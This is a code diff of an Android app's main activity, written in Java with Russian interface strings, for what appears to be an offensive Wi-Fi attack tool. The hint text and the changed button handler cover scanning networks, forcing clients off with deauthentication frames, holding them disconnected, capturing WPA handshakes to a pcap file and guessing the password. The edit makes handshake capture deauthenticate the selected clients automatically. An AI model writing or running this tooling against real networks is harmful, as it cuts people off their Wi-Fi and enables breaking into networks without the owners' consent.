@@ -48,7 +48,7 @@ public class MainActivity extends Activity {
         controlsScroll.addView(controls);
 
         TextView hints = new TextView(this);
-        hints.setText("1 скан · 2 поймать рукопожатие (4 попытки по 45 с) · 3 отключить всю сеть · 4 подобрать пароль · 5 найти устройства\n"
+        hints.setText("1 скан · 2 поймать рукопожатие (45 с, сам выбивает клиентов деаутами) · 3 отключить всю сеть · 4 подобрать пароль · 5 найти устройства\n"
             + "6/7 отключить всех/выбранное ОДИН РАЗ — клиент выбьет, он переподключится сам\n"
             + "8/9 держать отключёнными — деауты повторяются, пока не нажмёшь 10 «Стоп»\n"
             + "галочки — для нескольких устройств; отключение клиентов НЕ стирает пойманное рукопожатие —\n"
@@ -165,7 +165,7 @@ public class MainActivity extends Activity {
         cap.setOnClickListener(v -> {
             String[] n = selected();
             if (n == null) { log.setText("Сначала выбери сеть"); return; }
-            runAsync("capturehs " + n[0] + " " + n[2] + " 45 /data/local/tmp/capauto.pcap 4", 400, this::badgeHandshake);
+            runAsync("capturekick2 " + n[0] + " " + n[2] + " 45 /data/local/tmp/capauto.pcap " + checkedMacs(), 220, this::badgeHandshake);
         });
         deauth.setOnClickListener(v -> {
             String[] n = selected();
